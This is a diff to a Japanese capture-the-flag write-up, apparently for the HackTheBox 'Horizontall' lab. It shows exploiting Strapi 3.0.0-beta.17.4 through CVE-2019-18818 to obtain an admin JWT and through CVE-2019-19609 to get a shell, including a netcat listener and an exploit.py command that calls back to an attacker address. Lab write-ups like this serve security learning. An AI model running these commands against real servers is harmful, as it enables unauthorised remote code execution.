@@ -196,7 +196,7 @@ strapiのバージョンを確認すると、
 ```3.0.0-beta.17.4```であった。
 
 [CVE-2019-18818](https://github.com/rasyidfox/CVE-2019-18818)
-[CVE-2019-19609](https://github.com/D3m0nicw0lf/CVE-2019-19609)どちらも使えそうだ。
+[CVE-2019-19609](https://github.com/diego-tella/CVE-2019-19609-EXPLOIT)どちらも使えそうだ。
 
 ![[assets/Pasted image 20220123104111.png]]
 
@@ -232,9 +232,28 @@ b'{"jwt":"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwia
 
 ### CVE-2019-19609でシェルを取得
 
-[]
+[CVE-2019-19609のexploit](https://github.com/diego-tella/CVE-2019-19609-EXPLOIT))を使う。
+JWTというtokenが必要とのこと。
 
-また、JWT(Json Web Token)は```"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg"```ということも分かった。
+それはCVE-2019-18818で、JWT(Json Web Token)は```"eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg"```ということも分かっている。
+
+
+まずはローカルでListenする。
+
+```text
+$ nc -nvlp 9922
+```
+
+次はCVE-2019-19609のexploitを実行する。
+
+```text
+$ python3 exploit.py -d api-prod.horizontall.htb -jwt eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJpZCI6MywiaXNBZG1pbiI6dHJ1ZSwiaWF0IjoxNjQyOTAyOTY0LCJleHAiOjE2NDU0OTQ5NjR9.Q6nKruRLaUMvDRQvdfcsltXrpBDokOuNKlmBqq3K2pg -l 10.10.14.3 -p 9922
+```
+
+
+
+
+
 
 
 ### ブラウザにログインして、それっぽいID/PWで試し見る
